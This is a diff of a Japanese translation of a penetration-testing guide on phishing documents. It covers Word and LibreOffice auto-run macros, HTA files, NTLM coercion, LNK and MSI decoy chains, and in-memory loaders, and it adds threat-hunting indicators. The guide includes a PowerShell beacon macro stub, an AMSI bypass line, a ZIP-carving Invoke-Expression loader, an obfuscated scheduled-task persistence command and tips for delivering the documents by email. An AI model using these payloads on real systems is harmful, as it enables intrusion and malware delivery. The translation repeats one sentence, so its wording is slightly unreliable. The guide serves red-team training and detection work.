@@ -1,44 +1,44 @@
-# フィッシングファイルとドキュメント
+# <span class="translation-source-anchor" id="phishing-files--documents"></span>フィッシングファイルとドキュメント
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Office ドキュメント
+## <span class="translation-source-anchor" id="office-documents"></span>Office ドキュメント
 
-Microsoft Word はファイルを開く前に、ファイルデータの検証を行います。検証は、OfficeOpenXML 標準に基づいてデータ構造を識別する形で行われます。データ構造の識別中にエラーが発生すると、解析対象のファイルは開かれません。
+Microsoft Word は、ファイルを開く前にファイルデータの検証を行います。データ検証は、OfficeOpenXML 標準に照らしてデータ構造を識別する形で行われます。データ構造の識別中にエラーが発生した場合、解析対象のファイルは開かれません。
 
-通常、マクロを含む Word ファイルには `.docm` 拡張子が使われます。しかし、ファイル拡張子を変更して名前を変更しても、マクロの実行機能を維持できます。\
+通常、マクロを含む Word ファイルには `.docm` 拡張子が使用されます。ただし、ファイル拡張子を変更してファイル名を変更しても、マクロを実行する機能を維持することが可能です。\
 たとえば、RTF ファイルは仕様上マクロをサポートしていませんが、DOCM ファイルの拡張子を RTF に変更すると、Microsoft Word で処理され、マクロを実行できるようになります。\
-同じ内部構造と仕組みは、Microsoft Office Suite のすべてのソフトウェア（Excel、PowerPoint など）に当てはまります。
+同じ内部構造と仕組みは、Microsoft Office スイートのすべてのソフトウェア（Excel、PowerPoint など）に当てはまります。
 
-次のコマンドを使うと、一部の Office プログラムで実行される拡張子を確認できます。
+次のコマンドを使用して、一部の Office プログラムで実行される拡張子を確認できます。
 
 ```bash
 assoc | findstr /i "word excel powerp"
 ```
 
-DOCXファイルは、マクロを含むリモートテンプレート（File –Options –Add-ins –Manage: Templates –Go）を参照することで、マクロを「実行」することもできます。
+マクロを含むリモートテンプレートを参照する DOCX ファイル（ファイル – オプション – アドイン – 管理: テンプレート – 設定）も、マクロを「実行」できます。
 
-### 外部画像の読み込み
+### <span class="translation-source-anchor" id="external-image-load"></span>外部画像の読み込み
 
-移動先: _Insert --> Quick Parts --> Field_\
-_**Categories**: Links and References, **Filed names**: includePicture, and **Filename or URL**:_ http://<ip>/whatever
+次の場所に移動します: _挿入 --> クイック パーツ --> フィールド_\
+_**カテゴリ**: リンクと参照、**フィールド名**: includePicture、**ファイル名または URL**:_ http://<ip>/whatever
 
-![Office Documents - 外部画像の読み込み: 移動先: Insert -- Quick Parts -- Field](<../../images/image (155).png>)
+![Office ドキュメント - 外部画像の読み込み: 次の場所に移動します: 挿入 -- クイック パーツ -- フィールド](<../../images/image (155).png>)
 
-ドキュメントを作成するのではなく、受信したドキュメントを解析する場合は、[VBA macro analysis: junk code and UserForms](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms)を参照してください。
+ドキュメントを作成するのではなく、受信したドキュメントを解析する方法については、[VBA マクロの解析: ジャンクコードと UserForms](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms)を参照してください。
 
-### マクロのバックドア
+### <span class="translation-source-anchor" id="macros-backdoor"></span>マクロによるバックドア
 
 マクロを使用して、ドキュメントから任意のコードを実行できます。
 
-#### 自動読み込み関数
+#### <span class="translation-source-anchor" id="autoload-functions"></span>自動読み込み関数
 
-これらの使用頻度が高いほど、AVに検出される可能性も高くなります。
+一般的に使われているほど、AV に検出される可能性が高くなります。
 
 - AutoOpen()
 - Document_Open()
 
-#### マクロのコード例
+#### <span class="translation-source-anchor" id="macros-code-examples"></span>マクロコードの例
 
 ```vba
 Sub AutoOpen()
@@ -70,24 +70,24 @@ Set proc = GetObject("winmgmts:\\.\root\cimv2:Win32_Process")
 proc.Create "powershell <beacon line generated>
 ```
 
-#### メタデータを手動で削除する
+#### <span class="translation-source-anchor" id="manually-remove-metadata"></span>メタデータを手動で削除する
 
-**File > Info > Inspect Document > Inspect Document** に移動すると、Document Inspector が開きます。**Inspect** をクリックし、**Document Properties and Personal Information** の横にある **Remove All** をクリックします。
+**ファイル > 情報 > ドキュメントの検査 > ドキュメントの検査**に移動すると、ドキュメント検査ウィンドウが開きます。**検査**をクリックし、**ドキュメントのプロパティと個人情報**の横にある**すべて削除**をクリックします。
 
-#### Doc 拡張子
+#### <span class="translation-source-anchor" id="doc-extension"></span>DOC 拡張子
 
-完了したら、**Save as type** のドロップダウンを選択し、形式を **`.docx`** から Word 97-2003 **`.doc`** に変更します。\
-これは、**`.docx` には macro を保存できず**、macro 対応の **`.docm`** 拡張子には**敬遠される傾向がある**ためです（例: サムネイルアイコンに大きな `!` が表示され、一部の web/email gateway では完全にブロックされます）。したがって、この**旧式の `.doc` 拡張子が最善の妥協案**です。
+完了したら、**ファイルの種類**ドロップダウンを選択し、形式を **`.docx`** から **Word 97-2003 `.doc`** に変更します。\
+こうするのは、**`.docx`ファイルにはマクロを保存できず**、マクロ有効形式の拡張子 **`.docm`** には**悪いイメージ**が**つきまとう**ためです（たとえば、サムネイルアイコンに大きな`!`が表示され、ウェブ／メールゲートウェイによっては完全にブロックされます）。したがって、この**旧式の`.doc`拡張子が最善の妥協案**です。
 
-#### Malicious Macro Generator
+#### <span class="translation-source-anchor" id="malicious-macros-generators"></span>悪意あるマクロ生成ツール
 
-- MacOS
+- macOS
   - [**macphish**](https://github.com/cldrn/macphish)
-  - [**Mythic Macro Generator**](https://github.com/cedowens/Mythic-Macro-Generator)
+  - [**神話的マクロジェネレーター**](https://github.com/cedowens/Mythic-Macro-Generator)
 
-## LibreOffice ODT の自動実行マクロ（Basic）
+## <span class="translation-source-anchor" id="libreoffice-odt-auto-run-macros-basic"></span>LibreOffice ODTの自動実行マクロ（Basic）
 
-LibreOffice Writer の文書には Basic macro を埋め込み、macro を **Open Document** イベントに割り当てることで、ファイルを開いたときに自動実行できます（Tools → Customize → Events → Open Document → Macro…）。<sup>[[1]](#references)</sup> シンプルな reverse shell macro は次のとおりです。
+LibreOffice Writerの文書にはBasicマクロを埋め込み、マクロを**ドキュメントを開く**イベントに割り当てることで、ファイルを開いたときに自動実行できます（ツール → カスタマイズ → イベント → ドキュメントを開く → マクロ…）。<sup>[[1]](#references)</sup>シンプルなリバースシェルマクロは次のようになります：
 
 ```vb
 Sub Shell
@@ -95,18 +95,18 @@ Sub Shell
 End Sub
 ```
 
-二重引用符（`""`）が文字列内にある点に注意してください。LibreOffice Basicでは、リテラルの引用符をエスケープするために使用されます。そのため、`...==""")` で終わるpayloadでは、内部コマンドとShell引数の両方の引用符が正しく閉じられます。
+文字列内の二重引用符（`""`）に注目してください。LibreOffice Basicでは、文字列としての引用符をエスケープするために使います。そのため、`...==""")`で終わるペイロードでは、内部コマンドとShell引数の両方の括弧が正しく対応します。
 
-配信のヒント:
+送信時のヒント：
 
-- `.odt` として保存し、ドキュメントイベントにマクロを割り当てて、開いたときにすぐ実行されるようにします。
-- `swaks` でメールを送信するときは、`--attach @resume.odt` を使用してください（添付ファイルとしてファイル名の文字列ではなくファイルのバイト列が送信されるよう、`@` が必要です）。これは、検証なしで任意の `RCPT TO` 宛先を受け入れるSMTPサーバーを悪用する場合に重要です。
+- `.odt`形式で保存し、マクロをドキュメントイベントに割り当てて、開いた直後に実行されるようにします。
+- `swaks`でメールを送信する場合は、`--attach @resume.odt`を使います（添付ファイルとしてファイル名の文字列ではなくファイルのバイト列を送信するには、`@`が必要です）。これは、検証なしで任意の`RCPT TO`宛先を受け付けるSMTPサーバーを悪用する際に重要です。
 
-## HTAファイル
+## <span class="translation-source-anchor" id="hta-files"></span>HTAファイル
 
-HTAは、**HTMLとスクリプト言語（VBScriptやJScriptなど）を組み合わせた**Windowsプログラムです。ユーザーインターフェースを生成し、ブラウザーのセキュリティモデルによる制約を受けずに、「完全に信頼された」アプリケーションとして実行されます。
+HTAは、**HTMLとスクリプト言語（VBScriptやJScriptなど）を組み合わせた**Windowsプログラムです。ユーザーインターフェースを生成し、ブラウザーのセキュリティモデルによる制約を受けずに「完全に信頼された」アプリケーションとして実行されます。
 
-HTAは**`mshta.exe`**を使って実行されます。通常、これは**Internet Explorerとともにインストール**されるため、`mshta` はIEに依存します。そのため、IEがアンインストールされていると、HTAは実行できません。
+HTAは **`mshta.exe`** を使って実行されます。通常、**Internet Explorer**とともに**インストール**されるため、**`mshta`はIEに依存します**。そのため、IEがアンインストールされていると、HTAを実行できません。
 
 ```html
 <--! Basic HTA Execution -->
@@ -163,19 +163,19 @@ HTAは**`mshta.exe`**を使って実行されます。通常、これは**Intern
 </script>
 ```
 
-## HTMLメール内の偽装添付ファイルカード
+## <span class="translation-source-anchor" id="fake-attachment-cards-in-html-email"></span>HTMLメール内の偽の添付ファイルカード
 
-HTMLメールでは、実際の添付ファイルを含めずに、メールプロバイダーのネイティブな添付ファイルプレビューカードを模倣できます。Talosは、Base64エンコードされた4つのインラインPNG MIMEパートから再構築されたGmailカードを確認しました。カード全体は1つのアンカーで囲まれており、`?m=<target-id>` の受信者値によって受信者ごとのトラッキングが可能になっていました。リンクは `http://` や `https://` ではなく `//` で始まっていました。このプロトコル相対形式はブラウザーで解決されますが、完全修飾URLのみを照合するURL抽出ツールでは見落とされる可能性があります。<sup>[[11]](#references)</sup>
+HTMLメールでは、実際の添付ファイルを含めずに、メールプロバイダーの標準的な添付ファイルプレビューカードを模倣できます。Talosは、Base64でエンコードされた4つのインラインPNG MIMEパートから再構成されたGmailカードを確認しました。カード全体の表示要素は1つのアンカーで囲まれており、`?m=<target-id>`の受信者値によって受信者ごとの追跡が可能になっていました。リンクは`//`で始まり、`http://`や`https://`ではありませんでした。このプロトコル相対形式はブラウザーが解決しますが、完全修飾URLだけに一致するURL抽出ツールでは見落とされることがあります。<sup>[[11]](#references)</sup>
 
-分析では、レンダリングされた添付ファイル一覧を信用せず、生のMIMEを調べてください。インライン画像パートが視覚的なカードをどのように構成しているかを再構築し、それを囲むアンカーを特定してから、プロトコル相対の `href` 値を正規化してURLを抽出します。<sup>[[11]](#references)</sup>
+分析時には、表示された添付ファイル一覧をうのみにせず、未加工のMIMEを調べてください。インライン画像パートがどのようにカードの表示を構成しているかを再構成し、それを囲むアンカーを特定したうえで、URLを抽出する前にプロトコル相対の`href`値を正規化します。<sup>[[11]](#references)</sup>
 
-エンベロープ／ヘッダーの送信者偽装とDMARCアライメントのテストについては、[SMTP mail spoofing countermeasures](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender)を参照してください。
+エンベロープ／ヘッダーの送信者なりすましとDMARCアラインメントのテストについては、[SMTPメールなりすまし対策](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender)をご覧ください。
 
-## NTLM Authenticationの強制
+## <span class="translation-source-anchor" id="forcing-ntlm-authentication"></span>NTLM認証の強制
 
-**NTLM authenticationを「リモートで」強制する**方法はいくつかあります。たとえば、ユーザーがアクセスするメールやHTMLに**不可視画像**を追加できます（HTTP MitMでも可能でしょうか？）。また、**フォルダーを開くだけで**認証が**トリガー**される**ファイルのアドレス**を被害者に送る方法もあります。
+**リモートからNTLM認証を強制する**方法はいくつかあります。たとえば、ユーザーがアクセスするメールやHTMLに**不可視の画像**を追加できます（HTTP MitMでも可能でしょうか？）。また、**ファイルのアドレス**を被害者に送信し、**フォルダーを開くだけで** **トリガー**される**認証**を発生させることもできます。
 
-**以下のページで、これらの方法やその他のアイデアを確認してください:**
+**次のページで、これらのアイデアやその他の方法を確認してください。**
 
 
 {{#ref}}
@@ -187,38 +187,38 @@ HTMLメールでは、実際の添付ファイルを含めずに、メールプ�
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
 {{#endref}}
 
-### NTLM Relay
+### <span class="translation-source-anchor" id="ntlm-relay"></span>NTLM リレー
 
-ハッシュや認証情報を盗むだけでなく、**NTLM relay attacksも実行できる**ことを忘れないでください。
+ハッシュや認証情報を盗めるだけでなく、**NTLMリレー攻撃を実行する**こともできる点を忘れないでください。
 
-- [**NTLM Relay attacks**](../pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#ntml-relay-attack)
-- [**AD CS ESC8 (NTLM relay to certificates)**](../../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints-esc8)
+- [**NTLMリレー攻撃**](../pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#ntml-relay-attack)
+- [**AD CS ESC8（NTLMリレーによる証明書取得）**](../../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints-esc8)
 
-## `ftp.exe` を使ったLNKによるローカルコマンドのステージング
+## <span class="translation-source-anchor" id="lnk-to-ftpexe-local-command-staging"></span>`ftp.exe`へのLNKによるローカルコマンドのステージング
 
-ショートカットから `ftp.exe -s:icon.ico` を起動し、画像拡張子に偽装したテキスト形式のコマンドファイルを読み込ませることができます。<sup>[[12]](#references)</sup> `-s:` オプションはローカルのFTPコマンドを読み込みます。Windows 8以降では、このファイルをUTF-8でエンコードする必要があります。<sup>[[13]](#references)</sup> `!` で始まる行は、FTPサーバーにコマンドを送信せず、`cmd /c` を介してローカルコマンドを実行します。このローカル実行経路では、FTP接続は不要です。<sup>[[14]](#references)</sup> 報告された手法では、FTPスクリプトから2つ目のコマンドファイルに到達していました。`!` で始まる行全体が重要です。`!more res.ico` だけならファイルを表示しますが、`cmd` へのパイプを使うと内容を実行します。<sup>[[12]](#references)[[14]](#references)</sup>
+ショートカットから、画像拡張子に偽装したテキストのコマンドファイルを使って`ftp.exe -s:icon.ico`を起動できます。<sup>[[12]](#references)</sup> `-s:`オプションはローカルのFTPコマンドを読み込みます。Windows 8以降では、そのファイルはUTF-8でエンコードされている必要があります。<sup>[[13]](#references)</sup> `!`で始まる行は、FTPサーバーにコマンドを送信せずに、`cmd /c`を通じてローカルコマンドを実行します。このローカル実行経路では、FTP接続は必要ありません。<sup>[[14]](#references)</sup>報告された一連の手口では、FTPスクリプトから2つ目のコマンドファイルが実行されました。`!`を含む行全体が重要です。`!more res.ico`だけではファイルを表示するにとどまりますが、パイプで`cmd`に渡すと、その内容が実行されます。<sup>[[12]](#references)[[14]](#references)</sup>
 
-同じ手法では、更新のたびに新しい実行ファイルをインストールする代わりに、書き込み可能なコマンドファイルを定期タスクで再読み込みしていました。タスクのアクションは `conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd` で、ファイルには実行時に指示を取得するコマンドが含まれていました。関連する別の手法では、スケジュール実行の前に置き換え用のコマンドファイルをダウンロードしていました。タスクの実行時にファイルが存在し、読み取り可能である必要があります。また、`conhost` によってタスクの権限が、設定されたユーザートークンを超えて昇格することはありません。<sup>[[12]](#references)</sup> タスクの仕組みについては、[scheduled-task execution](../../windows-hardening/lateral-movement/atexec.md)を参照してください。
+同じ一連の手口では、更新ごとに新しい実行ファイルをインストールする代わりに、書き込み可能なコマンドファイルを定期タスクで再読み込みしていました。タスクのアクションは`conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd`で、ファイルには実行時に指示を取得するコマンドが含まれていました。関連する別の手法では、スケジュール実行の前に置き換え用のコマンドファイルをダウンロードしていました。タスクの実行時にファイルが存在し、読み取り可能である必要があります。`conhost`によって、タスクに設定されたユーザートークンより高い権限で実行されることはありません。<sup>[[12]](#references)</sup>タスクの仕組みについては、[スケジュールされたタスクの実行](../../windows-hardening/lateral-movement/atexec.md)を参照してください。
 
-## 隠しMSIとおとり文書を含むVHDXショートカット
+## <span class="translation-source-anchor" id="vhdx-shortcut-with-hidden-msi-and-decoy-document"></span>隠しMSIと偽装文書を含むVHDXショートカット
 
-マウントしたVHDXでは、同じボリューム内にMSIとおとりのスプレッドシートを隠したまま、見える場所にLNKを表示できます。報告された手法では、LNKは `cmd.exe /c Visa_Details.msi & Attachment-2.xls` を使用していました。区切り文字 `&` により、インストーラーコマンドが失敗してもおとり文書が開きます。文書が開いたことは、インストールが成功した証拠ではありません。これは[MSI custom-action execution](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md)の配布方法の一種であり、それ自体がMSIによる権限昇格というわけではありません。<sup>[[12]](#references)</sup>
+マウントしたVHDXでは、同じボリューム内にMSIと偽装用のスプレッドシートを隠しつつ、目に見えるLNKを表示できます。報告された一連の手口では、LNKから`cmd.exe /c Visa_Details.msi & Attachment-2.xls`を実行していました。`&`区切りにより、インストーラーのコマンドが失敗しても偽装文書が開きます。文書が開いたからといって、インストールが成功した証拠にはなりません。これは[MSIカスタムアクションの実行](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md)を利用した配布方法の一種であり、それ自体がMSIによる権限昇格を意味するわけではありません。<sup>[[12]](#references)</sup>
 
-このMSIでは、`CustomAction.Type` の **194** は、`Binary` テーブルに格納されたEXE（**2**）に、戻り値を無視するフラグ（**64**）と非同期フラグ（**128**）を組み合わせた値です。**64 + 128** の組み合わせでは、Windows InstallerはEXEの終了を待ちません。128フラグだけの場合は、シーケンスの最後まで待機します。<sup>[[15]](#references)[[16]](#references)</sup> 実行をその埋め込みEXEに帰属させる前に、アクションの `Source` を `Binary` テーブルと照合し、`InstallExecuteSequence` 内の配置を確認してください。<sup>[[12]](#references)[[15]](#references)</sup> [WebDAV UNC path can deliver a remote MSI](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path)を使ってリモートMSIを配布できますが、これは別の侵入経路です。
+このMSIでは、`CustomAction.Type` **194**は、`Binary`テーブルに格納されたEXE（**2**）に、戻りコードを無視するフラグ（**64**）と非同期実行フラグ（**128**）を組み合わせています。**64 + 128**の組み合わせでは、Windows InstallerはEXEの終了を待ちません。128フラグだけの場合は、シーケンスの最後まで待機します。<sup>[[15]](#references)[[16]](#references)</sup>埋め込みEXEが実行されたと判断する前に、アクションの`Source`を`Binary`テーブルと照合し、`InstallExecuteSequence`内での配置を確認してください。埋め込みEXEが実行されたと判断する前に確認してください。<sup>[[12]](#references)[[15]](#references)</sup> [WebDAV UNCパスを使ってリモートMSIを配布することもできます](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path)が、これは別の侵入経路です。
 
-## LNK Loader + ZIP内蔵Payload（fileless chain）
+## <span class="translation-source-anchor" id="lnk-loaders--zip-embedded-payloads-fileless-chain"></span>LNKローダー + ZIP埋め込みペイロード（ファイルレスチェーン）
 
-効果的なcampaignでは、正規のおとり文書（PDF/DOCX）2つと悪意のある .lnk を含むZIPを配布します。仕掛けは、実際のPowerShell loaderがZIPの生バイト列内に固有のmarkerの後ろに格納されており、.lnkがそこから切り出して、すべてメモリ上で実行する点です。<sup>[[2]](#references)</sup>
+非常に効果的なキャンペーンでは、正規の偽装文書（PDF/DOCX）2つと悪意のある .lnk を含む ZIP が配信されます。仕掛けは、実際の PowerShell ローダーが一意のマーカーの後ろにある ZIP の生バイト列内に保存されており、.lnk がそこから切り出して完全にメモリ上で実行することです。<sup>[[2]](#references)</sup>
 
-.lnkのPowerShellワンライナーで実装される一般的な流れ:
+.lnk の PowerShell ワンライナーで実装される一般的な流れ：
 
-1) Desktop、Downloads、Documents、%TEMP%、%ProgramData%、および現在の作業ディレクトリの親ディレクトリなど、一般的なパスから元のZIPを探す。
-2) ZIPのバイト列を読み込み、ハードコードされたmarker（例: xFIQCV）を探す。marker以降のすべてが埋め込みPowerShell payload。
-3) ZIPを%ProgramData%にコピーして展開し、おとりの.docxを開いて正規の動作に見せる。
-4) 現在のプロセスでAMSIをバイパスする: [System.Management.Automation.AmsiUtils]::amsiInitFailed = $true
-5) 次のstageを難読化解除する（例: すべての # 文字を削除する）し、メモリ上で実行する。
+1) 一般的なパス（Desktop、Downloads、Documents、%TEMP%、%ProgramData%、および現在の作業ディレクトリの親）から元の ZIP を探します。
+2) ZIP のバイト列を読み込み、ハードコードされたマーカー（例：xFIQCV）を見つけます。マーカー以降のすべてが埋め込み PowerShell ペイロードです。
+3) ZIP を %ProgramData% にコピーしてそこに展開し、正規のファイルに見せかけるために偽装用の .docx を開きます。
+4) 現在のプロセスで AMSI を回避します：`[System.Management.Automation.AmsiUtils]::amsiInitFailed = $true`
+5) 次のステージの難読化を解除し（例：すべての # 文字を削除）、メモリ上で実行します。
 
-埋め込みstageを切り出して実行するPowerShellの基本例:
+埋め込みステージを切り出して実行する PowerShell のコード骨格の例：
 
 ```powershell
 $marker   = [Text.Encoding]::ASCII.GetBytes('xFIQCV')
@@ -237,35 +237,35 @@ $code  = [Text.Encoding]::UTF8.GetString($stage) -replace '#',''
 Invoke-Expression $code
 ```
 
-メモ
-- 配信では、信頼性の高いPaaSサブドメイン（例: *.herokuapp.com）が悪用されることが多く、ペイロードの配信を制限する場合があります（IP/UAに応じて無害なZIPを配信するなど）。
-- 次のステージでは、base64/XORで暗号化されたshellcodeを復号し、Reflection.Emit + VirtualAlloc経由で実行することが多く、ディスク上の痕跡を最小限に抑えます。
+説明
+- 配信では、信頼性の高い PaaS サブドメイン（例：*.herokuapp.com）が悪用されることが多く、ペイロードへのアクセスを制限する場合もあります（IP/UA に応じて無害な ZIP を配信）。
+- 次のステージでは、base64/XOR で暗号化されたシェルコードを復号し、Reflection.Emit + VirtualAlloc で実行することがよくあります。これによりディスク上の痕跡を最小限に抑えます。
 
-同じチェーンで使われるPersistence
-- Microsoft Web BrowserコントロールのCOM TypeLib hijackingにより、IE/Explorerや、このコントロールを埋め込んだアプリがペイロードを自動的に再起動するようにします。<sup>[[2]](#references)[[4]](#references)</sup> 詳細とすぐに使えるコマンドはこちら:
+同じチェーンで使用される永続化手法
+- Microsoft Web Browser コントロールの COM TypeLib ハイジャックにより、IE/Explorer やこれを埋め込んだアプリがペイロードを自動的に再起動します。<sup>[[2]](#references)[[4]](#references)</sup>詳細とすぐに使えるコマンドはこちら：
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/com-hijacking.md
 {{#endref}}
 
-脅威ハンティング/IOC
-- アーカイブデータの末尾にASCIIマーカー文字列（例: xFIQCV）が追加されたZIPファイル。
-- 親フォルダー/ユーザーフォルダーを列挙してZIPを探し、おとり文書を開く.lnk。
-- [System.Management.Automation.AmsiUtils]::amsiInitFailedによるAMSIの改ざん。
-- 信頼性の高いPaaSドメインでホストされたリンクで終わる、長期間続く業務上のスレッド。
+Hunting/IOCs
+- アーカイブデータの末尾に ASCII マーカー文字列（例：xFIQCV）が追加された ZIP ファイル。
+- 親フォルダーやユーザーフォルダーを列挙して ZIP を探し、偽装文書を開く .lnk。
+- `[System.Management.Automation.AmsiUtils]::amsiInitFailed` による AMSI の改変。
+- 信頼された PaaS ドメインでホストされたリンクで終わる、長期間続く業務関連のメールスレッド。
 
-## LNKでおとりを先に表示するステージング → scheduled-taskによるPersistence → 信頼されたCPLのサイドローディング
+## <span class="translation-source-anchor" id="lnk-decoy-first-staging--scheduled-task-persistence--trusted-cpl-side-loading"></span>LNK による偽装文書の先行表示 → タスクスケジューラによる永続化 → 信頼された CPL のサイドローディング
 
-繰り返し確認されるパターンの一つは、**文書を装った`.lnk`**が無害なおとりをただちに開く一方で、バックグラウンドで実際のチェーンを準備するものです。<sup>[[3]](#references)</sup>
+繰り返し見られるもう一つのパターンは、**文書を装った `.lnk`** が無害な誘い文句をすぐに開く一方で、バックグラウンドでは本物のチェーンを準備するものです。<sup>[[3]](#references)</sup>
 
-確認されたワークフロー:
-1. ショートカットは**PDFを装い**、`conhost.exe`などのプロキシを使って、難読化されたPowerShell downloaderを起動します。
-2. PowerShellは明白なトークン（`iw''r`、`g''c''i`、`r''e''n`、`c''p''i`、`&(g''cm sch*)`）を分割し、`iwr`、`gci`、`ren`、`cpi`、`schtasks`を探す単純な検知を回避します。
-3. stagerは**おとり文書を先にダウンロード**して被害者に開かせ、その後、バックグラウンドで悪意あるファイルを再構築します。
-4. ペイロードは**無関係な拡張子**で書き込まれた後、埋め込み文字を削除して名前が変更されることがあります。これにより、明白な`.exe` / `.cpl`の痕跡が現れるのを遅らせます。
-5. ユーザーが書き込み可能なパスにある信頼されたホストバイナリを起動する、**分単位のscheduled task**によってPersistenceが確立されます。
+確認された手順：
+1. ショートカットは**PDFを装い**、`conhost.exe` などのプロキシを使って難読化された PowerShell ダウンローダーを起動します。
+2. PowerShell は明白なトークン（`iw''r`、`g''c''i`、`r''e''n`、`c''p''i`、`&(g''cm sch*)`）を分割するため、`iwr`、`gci`、`ren`、`cpi`、`schtasks` を探す単純な検知ではコマンドを見逃します。
+3. ステージャーは**まず偽装文書をダウンロードし**、被害者向けにそれを開いてから、バックグラウンドで悪意のあるファイルを再構成します。
+4. ペイロードは**偽装用の拡張子**を付けて保存し、後からダミー文字を取り除いて名前を変更することで、明白な`.exe` / `.cpl`ファイルの出現を遅らせることがあります。
+5. ユーザーが書き込み可能なパスから信頼されたホストバイナリを起動する、**分単位のスケジュールタスク**によって永続化します。
 
-このパターンから得られる、最小限のハンティングの手がかり:
+このパターンから得られる、最小限のハンティングの手掛かり：
 
 ```powershell
 # Suspicious split-token PowerShell seen in LNK chains
@@ -274,25 +274,25 @@ r''e''n
 &(g''cm sch*) /create /Sc minute /tn GoogleErrorReport /tr "$env:PUBLIC\Fondue"
 ```
 
-認識しておくと役立つステージング構成:
+認識しておくと役立つステージング構成：
 - `C:\Users\Public\<decoy>.pdf`
 - `C:\Users\Public\<trusted>.exe`
-- `C:\Users\Public\<malicious>.cpl` or `.dll`
+- `C:\Users\Public\<malicious>.cpl` または `.dll`
 - `C:\Windows\Tasks\<blob>.dat`
 
-### 2つ目のステージがステルス性に優れている理由
+### <span class="translation-source-anchor" id="why-the-second-stage-is-stealthy"></span>第2段階が隠密性に優れている理由
 
-Rapid7のケーススタディでは、スケジュールされたタスクが **`Fondue.exe`** を `C:\Users\Public\` から繰り返し起動していました。**`APPWIZ.cpl`** がその隣に配置され、**`RunFODW`** をエクスポートしていたため、信頼されたMicrosoftのバイナリは正規のシステムコピーではなく、攻撃者のCPLをサイドロードしました。
+Rapid7のケーススタディでは、スケジュールタスクが`C:\Users\Public\`から **`Fondue.exe`** を繰り返し起動していました。**`APPWIZ.cpl`** がその隣に配置され、**`RunFODW`** をエクスポートしていたため、信頼されたMicrosoftバイナリは正規のシステムコピーではなく、攻撃者のCPLをサイドロードしました。
 
-CPLは次の処理を行います:
-- `C:\Windows\Tasks\editor.dat` から **AES-256-CBC** のblobを読み込む
+その後、CPLは次の処理を行います：
+- `C:\Windows\Tasks\editor.dat`から**AES-256-CBC**のデータを読み取る
 - **Windows CNG / `bcrypt.dll`** を使って復号する
-- 実行可能メモリを確保し、復号したshellcodeをコピーする
-- shellcodeのポインターを **`EnumUILanguagesW`** のコールバックとして渡し、間接的に実行する
+- 実行可能メモリを確保し、復号したシェルコードをコピーする
+- シェルコードのポインターを **`EnumUILanguagesW`** のコールバックとして渡し、間接的に実行する
 
-最後の手順は個別にハンティングする価値があります。マルウェアは、直接の `((void(*)())buf)()` ジャンプを避け、実行を移すために、コールバックを受け取る**正規のWinAPI**を悪用することがよくあります。
+最後の手順は別途ハンティングする価値があります。マルウェアは直接的な`((void(*)())buf)()`ジャンプを避け、代わりに**コールバックを受け取る正規のWinAPI**を悪用して実行を移すことがよくあります。
 
-このキャンペーンで復号されたペイロードは **Donut** shellcodeで、その後、最終PEをすべてメモリ上にマッピングし、実行を引き継ぐ前に現在のプロセス内で **AMSI/WLDP/ETW** にパッチを適用しました。サイドローディングとメモリ常駐型の後処理について詳しくは、以下を参照してください:
+このキャンペーンで復号されたペイロードは**Donut**シェルコードで、最終PEを完全にメモリ上にマッピングし、実行を引き継ぐ前に現在のプロセス内で**AMSI/WLDP/ETW**にパッチを適用しました。サイドローディングとメモリ常駐型の後処理について詳しくは、こちらを参照してください：
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/dll-hijacking/README.md
@@ -302,30 +302,30 @@ CPLは次の処理を行います:
 ../../windows-hardening/av-bypass.md
 {{#endref}}
 
-実用的なハンティングの着眼点:
-- `.lnk` が `powershell.exe` または `conhost.exe` を起動し、その後、見せかけの文書が表示される。
-- `C:\Users\Public\` への短時間のダウンロード後、意味のない拡張子からすぐに名前が変更される。
-- `GoogleErrorReport` のような無難な名前のスケジュールされたタスクが、**ユーザーが書き込み可能なディレクトリ**から実行される。
+実践的なハンティングの着眼点：
+- `.lnk`が`powershell.exe`または`conhost.exe`を起動し、その後、ユーザーに見えるデコイ文書が表示される。
+- **`C:\Users\Public\`** への短時間のダウンロード後、意味のない拡張子から直ちに名前が変更される。
+- `GoogleErrorReport`のような目立たない名前のスケジュールタスクが、**ユーザーが書き込み可能なディレクトリ**から実行される。
 - 信頼されたバイナリが、同じ非システムディレクトリから **`.cpl` / `.dll`** ファイルを読み込む。
-- **`C:\Windows\Tasks\`** に書き込まれたBase64のテキストblobが、サイドロードされたモジュールによって読み込まれる。
+- **`C:\Windows\Tasks\`** 配下に書き込まれたBase64テキストのデータが、その後サイドロードされたモジュールによって読み取られる。
 
-## 画像内のステガノグラフィ区切りペイロード（PowerShell stager）
+## <span class="translation-source-anchor" id="steganography-delimited-payloads-in-images-powershell-stager"></span>画像内のステガノグラフィー区切りペイロード（PowerShellステージャー）
 
